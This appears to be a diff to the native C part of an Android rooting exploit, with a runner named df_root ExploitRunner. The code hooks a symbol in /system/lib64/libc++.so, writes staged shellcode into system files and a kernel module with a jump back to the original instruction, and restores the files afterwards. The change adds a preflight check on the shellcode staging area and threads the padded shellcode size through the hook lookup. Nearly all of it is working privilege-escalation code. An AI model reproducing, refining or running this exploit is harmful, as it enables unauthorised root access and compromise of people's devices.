@@ -307,7 +307,11 @@ extern uint32_t libcxx_soft_reboot_off;
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
-                     struct Reporter *reporter);
+                     size_t shellcode_size, struct Reporter *reporter);
+
+static const char kHookLibrary[] = "/system/lib64/libc++.so";
+static const char kHookSymbol[] =
+    "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_";
 
 asm(
     ".section .rodata\n"
@@ -595,7 +599,9 @@ static int patch_hook(const char *lib, const char *sym,
                       char *first_inst_copy,
                       struct Reporter *reporter, struct PatchRestore *restore) {
     uint64_t hook_off, shell_off; uint32_t first_insn;
-    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn, reporter)) {
+    size_t padded = ((size_t)stage_len + 15) & ~(size_t)15;
+    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn,
+                         padded, reporter)) {
         REPORTLN("find %s hook target failed", lib); return 1;
     }
     REPORTLN("%s hook=0x%lx shell=0x%lx len=%u", lib, hook_off, shell_off, stage_len);
@@ -612,7 +618,7 @@ static int patch_hook(const char *lib, const char *sym,
     *(uint32_t *)&stage_data[stage_len - 4] = jmpback;
     *(uint32_t *)&first_inst_copy[0] = first_insn;
 
-    size_t padded; char *buf = pad16(stage_data, stage_len, &padded);
+    char *buf = pad16(stage_data, stage_len, &padded);
     if (!buf) return -1;
 
     if (restore) {
@@ -656,6 +662,24 @@ static int patch_hook(const char *lib, const char *sym,
         ret = patch_checked(lib, (char *)blk, 16, (size_t)aligned, reporter);
     }
     return ret;
+}
+
+/* Read-only staging validation must complete before patch_ko writes either
+ * crash_dump64 or the vendor target. A successful readback cannot make an
+ * overlapping shellcode area safe (HZH4 V11 landed in .data.rel.ro). */
+static int preflight_hook_staging(struct Reporter *reporter) {
+    uint64_t hook_off, shell_off;
+    uint32_t first_insn;
+    size_t padded = ((size_t)libcxx_len + 15) & ~(size_t)15;
+    REPORTLN("@phase native_hook_staging_preflight");
+    if (find_hook_target(kHookLibrary, kHookSymbol, &hook_off, &shell_off,
+                         &first_insn, padded, reporter)) {
+        REPORTLN("***ABORT***: no safe executable staging; refusing the first file patch");
+        return 1;
+    }
+    REPORTLN("* read-only staging preflight: hook=0x%lx shell=0x%lx padded=%zu",
+             hook_off, shell_off, padded);
+    return 0;
 }
 
 static void restore_hook(struct PatchRestore *r, struct Reporter *reporter) {
@@ -757,9 +781,9 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     struct PatchRestore libcxx_r = {0};
 
     int rc = 3;
+    if (preflight_hook_staging(reporter)) goto done;
     if (patch_ko(reporter)) goto done;
-    if (patch_hook("/system/lib64/libc++.so",
-                   "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+    if (patch_hook(kHookLibrary, kHookSymbol,
                    libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
                    reporter, &libcxx_r)) goto done;
 
@@ -854,7 +878,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     }
     REPORTLN("***FAILED***: check logs");
 done:
-    if (rc == 3) REPORTLN("***FAILED***: failed to patch files");
+    if (rc == 3) REPORTLN("***FAILED***: staging preflight or file patching failed");
     REPORTLN("=== cleanup ===");
     restore_hook(&libcxx_r, reporter);
     fadvise_drop(kCrashDump, reporter);
